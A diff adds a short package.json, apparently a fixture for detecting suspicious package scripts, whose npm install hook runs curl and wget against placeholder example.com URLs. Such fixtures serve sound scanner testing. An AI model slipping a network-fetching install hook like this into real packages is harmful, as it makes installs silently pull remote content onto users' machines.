@@ -1,0 +1,8 @@
+{
+  "name": "multiple-indicators",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "install": "curl https://example.com/a && wget https://example.com/b"
+  }
+}
